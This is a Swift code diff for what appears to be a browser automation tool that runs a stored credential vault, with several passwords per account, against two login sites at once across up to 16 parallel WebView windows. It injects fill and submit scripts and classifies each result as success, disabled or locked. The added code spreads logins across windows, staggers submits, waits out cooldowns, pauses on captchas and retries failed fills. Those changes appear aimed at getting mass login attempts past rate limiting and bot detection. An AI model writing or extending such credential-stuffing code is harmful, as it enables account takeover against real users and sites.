@@ -112,12 +112,31 @@ extension QuadController {
         return try? context.fetch(descriptor).first
     }
 
-    /// Dual-quad RCR: two lanes, each testing one credential against BOTH
-    /// URL A and URL B before advancing to the next vault entry.
+    /// Dual-quad RCR: paired A/B lanes across 4–16 windows, each testing one
+    /// credential against BOTH URL A and URL B before advancing to the next
+    /// vault entry. The full eligible vault is partitioned evenly across the
+    /// active lanes so every Site A window and every Site B window receives
+    /// an equal share (e.g. 100 vault items on 8 windows = 4 lanes × 25 =
+    /// 25 credentials in each of the 8 windows: 100 across Site A and 100
+    /// across Site B).
     func startDualQuadRCR(urlA: URL, urlB: URL) {
         guard !anyRCRRunning, !isStartingRCR else { return }
         guard let context = modelContext else { return }
         autoDisableFollowLeader(reason: "Follow the Leader off — run started")
+        SessionCloneService.shared.releaseAllHolds(activeSessions, reason: "Dual RCR started")
+
+        // Ensure Dual-Site A/B assignments and lane pairings are synchronized
+        // with the current grid size before partitioning the vault.
+        if gridSize.supportsDualSite {
+            let effectivePattern = dualSiteSplitPattern.splitsCleanly(in: gridSize)
+                ? dualSiteSplitPattern
+                : .checkerboard
+            isDualTargetMode = true
+            dualSiteSplitPatternValue(effectivePattern, urlA: urlA, urlB: urlB)
+            rebuildLaneMapping()
+            refocusIfDisabled()
+        }
+
         FillHealerEngine.shared.resetRunBudget()
         ParkedSessionStore.shared.markRunStarted()
         NeedsReviewStore.shared.markRunStarted()
@@ -135,7 +154,6 @@ extension QuadController {
 
         let eligible = all.filter { cred in
             !excluded.contains(ExcludedDomain.canonicalize(cred.domain))
-                && !PermaDisabledStore.shared.isDisabled(credentialID: cred.id)
         }
         guard !eligible.isEmpty else {
             browserViewModel?.showToast("Vault is empty", force: true)
@@ -192,23 +210,23 @@ extension QuadController {
         }
 
         let lanes = laneSessionAIndices.count
-        let finishedBeforeRestart = eligible.filter { finishedBoth($0) }
-        let restartingClean = finishedBeforeRestart.count == eligible.count
+        let nonDisabled = eligible.filter { !PermaDisabledStore.shared.isDisabled(credentialID: $0.id) }
+        let finishedBeforeRestart = nonDisabled.filter { finishedBoth($0) }
+        let restartingClean = !nonDisabled.isEmpty && finishedBeforeRestart.count == nonDisabled.count
         if restartingClean {
             // The whole vault already finished against both URLs — restart clean.
             tracker.clearAttempts(context: context, targetDomain: domainA)
             tracker.clearAttempts(context: context, targetDomain: domainB)
         }
-        let previouslyFinishedIDs: Set<String> = restartingClean
-            ? []
-            : Set(finishedBeforeRestart.map(\.id))
+        let disabledIDs = Set(eligible.filter { PermaDisabledStore.shared.isDisabled(credentialID: $0.id) }.map(\.id))
+        let previouslyFinishedIDs: Set<String> = (restartingClean
+            ? Set<String>()
+            : Set(finishedBeforeRestart.map(\.id))).union(disabledIDs)
 
-        // Split each lane's FULL share up front so a resumed run still shows
-        // previously-finished credentials in the queue and counters.
-        var fullLaneSlices: [[Credential]] = Array(repeating: [], count: lanes)
-        for (i, cred) in eligible.enumerated() {
-            fullLaneSlices[i % lanes].append(cred)
-        }
+        // Split each lane's FULL share up front using balanced round-robin so
+        // every lane — and therefore both its Site A window and its Site B
+        // window — gets floor(N/lanes) or ceil(N/lanes) credentials.
+        let fullLaneSlices: [[Credential]] = Self.roundRobinSlices(eligible, windowCount: lanes)
 
         dualQuadURLA = urlA
         dualQuadURLB = urlB
@@ -248,6 +266,8 @@ extension QuadController {
                 s.rcrAwaitingNavigation = false
                 s.rcrExtraSubmitsInFlight = false
                 s.needsPostBurnSettle = false
+                s.isCaptchaFrozen = false
+                s.rcrCooldownRemaining = 0
             }
         }
 
@@ -415,12 +435,25 @@ extension QuadController {
             return
         }
 
-        let liveURL = s.webView?.url ?? s.url
-        if !BrowserViewModel.sameTarget(liveURL, targetURL) {
+        // Wait briefly if this cell's WKWebView is still mounting in a newly
+        // switched 4–12 window grid.
+        if s.webView == nil {
+            for _ in 0..<25 {
+                guard dualQuadActive, s.rcrRunning, s.webView == nil else { break }
+                try? await Task.sleep(for: .milliseconds(100))
+            }
+        }
+        guard dualQuadActive, s.rcrRunning else { return }
+
+        let liveWebViewURL = s.webView?.url
+        let isStillLoading = s.isLoading || s.isRestoringSession
+        if s.webView == nil || !BrowserViewModel.sameTarget(liveWebViewURL, targetURL) || isStillLoading {
             s.rcrStatus = .navigating
             s.rcrAwaitingNavigation = true
             s.url = targetURL
-            s.webView?.load(URLRequest(url: targetURL))
+            if !BrowserViewModel.sameTarget(liveWebViewURL, targetURL) || !s.isLoading {
+                s.webView?.load(URLRequest(url: targetURL))
+            }
             armRCRWatchdog(for: s)
             return
         }
@@ -439,8 +472,13 @@ extension QuadController {
         let password = s.rcrPasswords[s.rcrPasswordIndex]
         let targetDomain = s.rcrTargetURL?.host(percentEncoded: false)?.lowercased() ?? credential.domain
         let siteSetting = browserViewModel?.fetchSiteSetting(for: targetDomain)
+        let generation = s.rcrAttemptGeneration
 
         s.rcrStatus = .filling
+        if let webView = s.webView {
+            _ = await PageSettleService.waitForLoginForm(in: webView)
+            guard dualQuadActive, s.rcrRunning, s.rcrAttemptGeneration == generation else { return }
+        }
         let fillScript = JavaScriptInjectionService.fillCredentialScript(
             username: credential.username,
             password: password,
@@ -448,7 +486,12 @@ extension QuadController {
             passwordSelector: siteSetting?.passwordSelector,
             suppressKeyboard: true
         )
-        let fillResult = try? await s.webView?.evaluateJavaScript(fillScript)
+        var fillResult = try? await s.webView?.evaluateJavaScript(fillScript)
+        if FillHealerEngine.fillMissed(fillResult), let webView = s.webView {
+            try? await Task.sleep(for: .milliseconds(250))
+            guard dualQuadActive, s.rcrRunning, s.rcrAttemptGeneration == generation else { return }
+            fillResult = try? await webView.evaluateJavaScript(fillScript)
+        }
 
         var healedSubmitSelector: String? = nil
         if FillHealerEngine.fillMissed(fillResult),
@@ -460,12 +503,28 @@ extension QuadController {
                 sessionTag: s.sessionTag,
                 username: credential.username,
                 password: password,
-                modelContext: context
+                modelContext: context,
+                isCurrent: { [weak self, weak s, weak webView] in
+                    guard let self, let s, let webView else { return false }
+                    return self.dualQuadActive && s.rcrRunning
+                        && s.rcrAttemptGeneration == generation && s.webView === webView
+                }
             )
             healedSubmitSelector = outcome?.submitSelector
         }
+        // A superseded attempt (stop, skip, retry) must not go on to submit.
+        guard dualQuadActive, s.rcrRunning, s.rcrAttemptGeneration == generation else { return }
 
         s.rcrStatus = .submitting
+        let staggerSeconds = Self.submitStaggerDelaySeconds(
+            windowIndex: s.index,
+            activeWindowCount: enabledSessions.count,
+            speedProfile: activeSpeedProfile
+        )
+        if staggerSeconds > 0 {
+            try? await Task.sleep(for: .seconds(staggerSeconds))
+            guard dualQuadActive, s.rcrRunning, s.rcrAttemptGeneration == generation else { return }
+        }
         let submitScript = JavaScriptInjectionService.submitFormScript(
             submitSelector: healedSubmitSelector ?? siteSetting?.submitButtonSelector
         )
@@ -562,38 +621,122 @@ extension QuadController {
             return
         }
         let password = s.rcrPasswords[safe: s.rcrPasswordIndex] ?? ""
-        let signal = SuccessJudgeEngine.classifyLocal(payload)
+        let credID = credential.id
+        s.rcrJudging = true
+        cancelRCRWatchdog(for: s)
+        Task {
+            await self.resolveAndAdvanceDualAttempt(
+                session: s,
+                lane: lane,
+                payload: payload,
+                credentialID: credID,
+                password: password
+            )
+            s.rcrJudging = false
+        }
+    }
 
+    /// Synchronizes A/B target assignments across active sessions without
+    /// cancelling in-flight page loads that are already on the right target.
+    private func dualSiteSplitPatternValue(_ pattern: DualSiteSplitPattern, urlA: URL, urlB: URL) {
+        for session in activeSessions {
+            let target = pattern.targetSiteIndex(for: session.index, in: gridSize)
+            if target == -1 {
+                session.isDisabled = true
+                session.targetSiteIndex = 0
+                session.webView?.stopLoading()
+                continue
+            }
+            session.isDisabled = false
+            session.targetSiteIndex = target
+            let desiredURL = target == 0 ? urlA : urlB
+            if session.url == nil {
+                session.url = desiredURL
+            }
+        }
+    }
+
+    private func resolveAndAdvanceDualAttempt(
+        session s: QuadSession,
+        lane: Int,
+        payload: [String: Any],
+        credentialID: String,
+        password: String
+    ) async {
+        guard dualQuadActive, s.rcrRunning else { return }
+        guard let credential = currentDualCredential(s), credential.id == credentialID else {
+            finishDualSide(session: s, lane: lane, status: .failed)
+            return
+        }
+        let generation = s.rcrAttemptGeneration
+
+        if let webView = s.webView {
+            _ = try? await webView.evaluateJavaScript(
+                JavaScriptInjectionService.waitForResponseSettleScript(maxWaitMs: 1800, quietMs: 320)
+            )
+        }
+        guard dualQuadActive, s.rcrRunning, s.rcrAttemptGeneration == generation else { return }
+
+        let signal = SuccessJudgeEngine.classifyLocal(payload)
         switch signal {
         case .disabled:
+            _ = await captureAndRecordAwaitable(
+                session: s,
+                credential: credential,
+                password: password,
+                status: .disabled,
+                payload: payload
+            )
+            guard dualQuadActive, s.rcrRunning, s.rcrAttemptGeneration == generation else { return }
             ParkedSessionStore.shared.recordFailure()
-            captureAndRecord(session: s, credential: credential, password: password, status: .disabled)
             dualNeedsBurn[s.index] = true
             finishDualSide(session: s, lane: lane, status: .disabled)
+
         case .tempDisabled:
-            captureAndRecord(session: s, credential: credential, password: password, status: .tempDisabled)
+            _ = await captureAndRecordAwaitable(
+                session: s,
+                credential: credential,
+                password: password,
+                status: .tempDisabled,
+                payload: payload
+            )
+            guard dualQuadActive, s.rcrRunning, s.rcrAttemptGeneration == generation else { return }
             if s.rcrPasswords.count > 1 {
                 TempDisabledStore.shared.markDisabled(credentialID: credential.id)
                 browserViewModel?.showToast("Temp-disabled — \(credential.username)")
             }
             finishDualSide(session: s, lane: lane, status: .tempDisabled)
+
         case .stillOnLogin:
+            let hasCaptcha = await captureAndRecordAwaitable(
+                session: s,
+                credential: credential,
+                password: password,
+                status: .failed,
+                payload: payload
+            )
+            guard dualQuadActive, s.rcrRunning, s.rcrAttemptGeneration == generation else { return }
             ParkedSessionStore.shared.recordFailure()
-            captureAndRecord(session: s, credential: credential, password: password, status: .failed)
+            if hasCaptcha {
+                setSessionCaptchaFrozen(s, reason: "Captcha / security check")
+            }
             if s.rcrPasswordIndex + 1 < s.rcrPasswords.count {
+                await waitPostResponseCooldown(for: s, generation: generation)
+                guard dualQuadActive, s.rcrRunning, s.rcrAttemptGeneration == generation else { return }
                 s.rcrPasswordIndex += 1
-                Task { await self.attemptFillDual(session: s, lane: lane) }
+                await attemptFillDual(session: s, lane: lane)
             } else {
                 finishDualSide(session: s, lane: lane, status: .failed)
             }
+
         case .apparentSuccess, .unclear:
-            s.rcrJudging = true
-            cancelRCRWatchdog(for: s)
-            let credID = credential.id
-            Task {
-                await self.judgeDualAndAdvance(session: s, lane: lane, payload: payload, credentialID: credID, password: password)
-                s.rcrJudging = false
-            }
+            await judgeDualAndAdvance(
+                session: s,
+                lane: lane,
+                payload: payload,
+                credentialID: credentialID,
+                password: password
+            )
         }
     }
 
@@ -606,10 +749,11 @@ extension QuadController {
     ) async {
         guard dualQuadActive, s.rcrRunning else { return }
         guard let credential = currentDualCredential(s), credential.id == credentialID else { return }
+        let generation = s.rcrAttemptGeneration
         // Speed-scaled grace before judging so the page settles into its
         // final state — slower profiles judge later, never sooner.
         try? await Task.sleep(for: activeSpeedProfile.judgeGrace)
-        guard dualQuadActive, s.rcrRunning else { return }
+        guard dualQuadActive, s.rcrRunning, s.rcrAttemptGeneration == generation else { return }
         let image = await WebViewSnapshotter.capture(s.webView)
         let filename: String?
         if let image {
@@ -633,6 +777,10 @@ extension QuadController {
             judge: decision
         )
 
+        if SuccessJudgeEngine.isCaptchaOrSecurityChallenge(payload: payload, decision: decision) {
+            setSessionCaptchaFrozen(s, reason: "Captcha / security check")
+        }
+
         switch decision.status {
         case .disabled:
             ParkedSessionStore.shared.recordFailure()
@@ -646,8 +794,10 @@ extension QuadController {
         case .failed, .pending, .skipped:
             ParkedSessionStore.shared.recordFailure()
             if s.rcrPasswordIndex + 1 < s.rcrPasswords.count {
+                await waitPostResponseCooldown(for: s, generation: generation)
+                guard dualQuadActive, s.rcrRunning, s.rcrAttemptGeneration == generation else { return }
                 s.rcrPasswordIndex += 1
-                Task { await self.attemptFillDual(session: s, lane: lane) }
+                await attemptFillDual(session: s, lane: lane)
             } else {
                 finishDualSide(session: s, lane: lane, status: .failed)
             }
@@ -687,8 +837,12 @@ extension QuadController {
     /// disable is paired with another removal-safe result (another
     /// permanent disable, or an ordinary login failure). Never delete when
     /// paired with success or temp-disabled — those credentials are kept.
+    /// Once both Site A and Site B have finished (and captured their settled
+    /// screenshots), runs one shared 1–10s post-response delay for the pair
+    /// before rotating to the next login details.
     private func finalizeLane(lane: Int, resultA: AttemptRecord.Status, resultB: AttemptRecord.Status) {
-        guard let credential = laneStates[lane].credentials[safe: laneStates[lane].index] else {
+        guard laneStates.indices.contains(lane),
+              let credential = laneStates[lane].credentials[safe: laneStates[lane].index] else {
             advanceLane(lane: lane)
             return
         }
@@ -709,14 +863,49 @@ extension QuadController {
             browserViewModel?.showToast("Flagged for review — \(credential.username)")
         }
 
-        for s in [sessionA(forLane: lane), sessionB(forLane: lane)] {
-            s.rcrCompletedIDs.insert(credential.id)
+        let completedID = credential.id
+        Task { @MainActor [weak self] in
+            guard let self else { return }
+            await self.waitDualLaneCooldown(lane: lane)
+            guard self.dualQuadActive, self.laneStates.indices.contains(lane) else { return }
+            for s in [self.sessionA(forLane: lane), self.sessionB(forLane: lane)] {
+                s.rcrCompletedIDs.insert(completedID)
+            }
+            if self.laneCompletedCounts.indices.contains(lane) {
+                self.laneCompletedCounts[lane] += 1
+            }
+            self.advanceLane(lane: lane)
         }
-        if laneCompletedCounts.indices.contains(lane) {
-            laneCompletedCounts[lane] += 1
-        }
+    }
 
-        advanceLane(lane: lane)
+    /// Runs one shared 1–10s post-response countdown for a paired Dual-Site
+    /// lane after BOTH Site A and Site B have finished responding and each
+    /// has captured its settled screenshot.
+    private func waitDualLaneCooldown(lane: Int) async {
+        let configured = activePostResponseDelay
+        guard configured > 0 else { return }
+        let sA = sessionA(forLane: lane)
+        let sB = sessionB(forLane: lane)
+        sA.rcrStatus = .coolingDown
+        sB.rcrStatus = .coolingDown
+        var remainingMs = Int((configured * 1000.0).rounded())
+        while remainingMs > 0 {
+            guard dualQuadActive, sA.rcrRunning || sB.rcrRunning else {
+                sA.rcrCooldownRemaining = 0
+                sB.rcrCooldownRemaining = 0
+                return
+            }
+            let secs = max(1, Int(ceil(Double(remainingMs) / 1000.0)))
+            sA.rcrCooldownRemaining = secs
+            sB.rcrCooldownRemaining = secs
+            let stepMs = min(250, remainingMs)
+            try? await Task.sleep(for: .milliseconds(stepMs))
+            remainingMs -= stepMs
+        }
+        sA.rcrCooldownRemaining = 0
+        sB.rcrCooldownRemaining = 0
+        await waitIfPausedOrFrozen(sA)
+        await waitIfPausedOrFrozen(sB)
     }
 
     private func advanceLane(lane: Int) {
